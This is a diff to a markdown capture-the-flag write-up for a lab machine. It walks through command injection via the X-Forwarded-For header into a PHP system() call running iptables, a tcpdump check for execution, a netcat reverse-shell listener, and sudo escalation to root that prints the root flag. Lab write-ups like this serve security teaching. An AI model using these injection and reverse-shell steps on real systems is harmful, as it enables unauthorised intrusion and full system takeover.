@@ -113,19 +113,48 @@ if (!($_SESSION['Authenticated'])) {
 ```
 As we can see the line ```system("sudo /usr/sbin/iptables -A INPUT -s " . $ip . " -j ACCEPT");``` adds our IP to iptables. For the $_SERVER['REMOTE_ADDR'] we can't do nothing, but we can modify the HTTP_X_FORWARDED_FOR in a HTTP request. There is no output on the page that can show if our command worked so we can start a listener on our machine and check if some package comes to us.
 
-<img width="773" height="413" alt="immagine" src="https://github.com/user-attachments/assets/6570c440-4ae5-476a-9a72-fd993e6a914c" />
+(Remember to leave a blank line at the end of the request)
+
+<img width="1221" height="658" alt="immagine" src="https://github.com/user-attachments/assets/a2bb7c76-0a74-4aba-adb4-c9c111cc5729" />
 
 ```
-$ sudo tcpdump -i tun0
+$ sudo tcpdump -ni tun0 icmp | grep 10.129.96.75
 tcpdump: verbose output suppressed, use -v[v]... for full protocol decode
 listening on tun0, link-type RAW (Raw IP), snapshot length 262144 bytes
-...SNIP...
-09:46:27.864856 IP 10.10.15.94.47246 > 10.129.96.75.http: Flags [S], seq 3307437389, win 64240, options [mss 1460,sackOK,TS val 2345908898 ecr 0,nop,wscale 10], length 0
-09:46:27.875238 IP 10.129.96.75.http > 10.10.15.94.47246: Flags [S.], seq 1540445732, ack 3307437390, win 65160, options [mss 1362,sackOK,TS val 348599923 ecr 2345908898,nop,wscale 7], length 0
-...SNIP...
+12:56:54.412691 IP 10.129.96.75 > 10.10.15.94: ICMP echo request, id 1, seq 1, length 64
+12:56:54.412719 IP 10.10.15.94 > 10.129.96.75: ICMP echo reply, id 1, seq 1, length 64
 ```
 
 We can now try to get a reverse shell
+
+<img width="613" height="662" alt="immagine" src="https://github.com/user-attachments/assets/69d6f98b-654b-4564-95fb-33b791255462" />
+
+```
+$ nc -lnvp 9001
+Listening on 0.0.0.0 9001
+Connection received on 10.129.96.75 50724
+/bin/sh: 0: can't access tty; job control turned off
+$ whoami
+www-data
+```
+We can run sudo with no password
+
+```
+$ sudo -l
+Matching Defaults entries for www-data on union:
+    env_reset, mail_badpass,
+    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+
+User www-data may run the following commands on union:
+    (ALL : ALL) NOPASSWD: ALL
+$ sudo su
+id
+uid=0(root) gid=0(root) groups=0(root)
+cat /root/root.txt
+38ae5a5946bf5fbc63e3d5237c5b0693
+```
+
+
 
 
 
